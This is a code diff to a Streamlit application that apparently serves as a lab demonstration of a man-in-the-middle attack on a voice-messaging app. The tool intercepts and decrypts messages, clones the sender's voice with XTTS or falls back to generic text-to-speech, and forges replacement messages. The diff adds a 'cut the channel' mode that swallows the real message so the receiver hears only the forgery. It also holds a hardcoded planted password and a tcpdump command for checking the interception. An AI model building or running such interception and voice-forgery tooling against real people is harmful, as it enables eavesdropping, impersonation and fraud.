@@ -64,7 +64,7 @@ TARGET_PASSWORD = "eyadmg8910"       # the password we planted in the list
 def get_proxy() -> MitmProxy:
     px = MitmProxy(listen_host="0.0.0.0", listen_port=PROXY_PORT,
                    target_host=RECEIVER_IP, target_port=APP_PORT,
-                   mode="passive", loot_dir=LOOT_DIR)
+                   mode="hold", loot_dir=LOOT_DIR)
     px.start()
     return px
 
@@ -242,13 +242,22 @@ def xtts_ready():
 
 
 def clone_voice(reference_wav, text, language):
+    import voice_clone
+    errors = []
+    # 1) real voice clone (XTTS) — needs PyTorch
     try:
-        import voice_clone
         return voice_clone.synthesize(reference_wav=reference_wav, text=text,
-                                      language=language), "XTTS-v2"
+                                      language=language), "XTTS-v2 (voice clone)"
     except Exception as exc:  # noqa: BLE001
-        st.session_state["clone_error"] = str(exc)
-        return make_stub_tone(), "STUB (XTTS unavailable here)"
+        errors.append(f"XTTS: {exc}")
+    # 2) offline OS text-to-speech — NO torch needed (generic voice)
+    try:
+        return voice_clone.tts_fallback(text, language), "pyttsx3 (offline TTS, generic voice)"
+    except Exception as exc:  # noqa: BLE001
+        errors.append(f"pyttsx3: {exc}")
+    # 3) last resort: a placeholder tone
+    st.session_state["clone_error"] = " | ".join(errors)
+    return make_stub_tone(), "STUB (no speech engine available)"
 
 
 def audio_bytes_from(v):
@@ -265,6 +274,8 @@ try:
     proxy = get_proxy()
     proxy.target_host = st.session_state.get("recv_ip", RECEIVER_IP)
     proxy.target_port = APP_PORT
+    # channel policy chosen in Phase 1 (default: cut the channel)
+    proxy.mode = st.session_state.get("channel_mode", "hold")
     intercepts = proxy.get_intercepts()
 except Exception:
     proxy, intercepts = None, []
@@ -428,14 +439,30 @@ with tab1:
             f"(the receiver's *real* IP — NOT this attacker) and **port = {APP_PORT}**, "
             f"then record & send.")
 
-    st.markdown("### D. Verify the interception worked")
+    st.markdown("### D. What happens to the sender's message?")
+    policy = st.radio(
+        "Channel policy",
+        ["Cut the channel — the receiver gets NOTHING until you forge (active attack)",
+         "Eavesdrop only — the receiver still gets the original (passive attack)"],
+        key="channel_policy_radio",
+        help="Cut = you are in control: the real message is swallowed; the receiver "
+             "only ever hears the message YOU forge and send in Phase 4.")
+    st.session_state["channel_mode"] = "hold" if policy.startswith("Cut") else "passive"
+    if proxy:
+        proxy.mode = st.session_state["channel_mode"]
+
+    st.markdown("### E. Verify the interception worked")
     st.code(f"sudo tcpdump -i {iface} -n host {sip} and tcp port {APP_PORT}", language="bash")
     st.markdown(f"**Easiest check:** after the sender sends, the message appears in the "
-                f"**② Decrypt** tab (and the *intercepted messages* counter rises). "
-                f"That proves the traffic passed through you.")
+                f"**② Decrypt** tab (and the *intercepted messages* counter rises).")
     if proxy:
-        st.success(f"🟢 Your proxy is live on port {PROXY_PORT}; it will relay captured "
-                   f"traffic on to the real receiver `{rip}`.")
+        if st.session_state.get("channel_mode") == "hold":
+            st.success(f"🟢 Proxy live on port {PROXY_PORT}, mode **CUT**: the sender's "
+                       f"message is swallowed; the receiver `{rip}` gets only what you "
+                       f"forge in **④ Forge & resend**.")
+        else:
+            st.success(f"🟢 Proxy live on port {PROXY_PORT}, mode **eavesdrop**: the "
+                       f"receiver `{rip}` still gets the original while you read it.")
 
 # ---------------------------------------------------------------------------
 # PHASE 2 — DECRYPT
@@ -522,15 +549,25 @@ with tab2:
 with tab3:
     st.subheader("Phase 3 — clone the sender's voice (optional)")
     _xok, _xwhy = xtts_ready()
+    try:
+        import voice_clone as _vc
+        _ttsok = _vc.tts_available()
+    except Exception:
+        _ttsok = False
     if _xok:
-        st.caption("🟢 Cloning engine ready. First run downloads the model (~1.8 GB); "
-                   "on CPU each clip takes ~30 s.")
+        st.success("🟢 **Voice clone (XTTS) available** — real clone of the sender's "
+                   "voice. First run downloads the model (~1.8 GB); on CPU ~30 s/clip.")
+    elif _ttsok:
+        st.warning("🟡 XTTS voice-clone not available here, so Generate will use the "
+                   "**offline text-to-speech** engine instead: a real spoken message in "
+                   "a *generic* voice (not the sender's). Good enough to forge & send.\n\n"
+                   f"(XTTS reason: `{_xwhy}`)")
     else:
-        st.error("🔴 The real cloning engine is **not available in this Python**, so "
-                 "Generate will play a placeholder tone instead of a real clone.\n\n"
-                 f"Reason: `{_xwhy}`\n\n"
-                 "Fix: launch with **`./run.sh --clone`** (system python3, which has "
-                 "PyTorch) — not `uv run`.")
+        st.error("🔴 No speech engine available — Generate will play a placeholder tone.\n\n"
+                 f"XTTS: `{_xwhy}`\n\n"
+                 "Fix (either one): `pip install pyttsx3` for offline TTS "
+                 "(on Linux also `sudo apt install -y espeak-ng`), **or** run with "
+                 "`./run.sh --clone` for the full XTTS voice clone.")
     if not intercepts:
         st.warning("Capture a message first — it becomes the reference voice.")
     else:
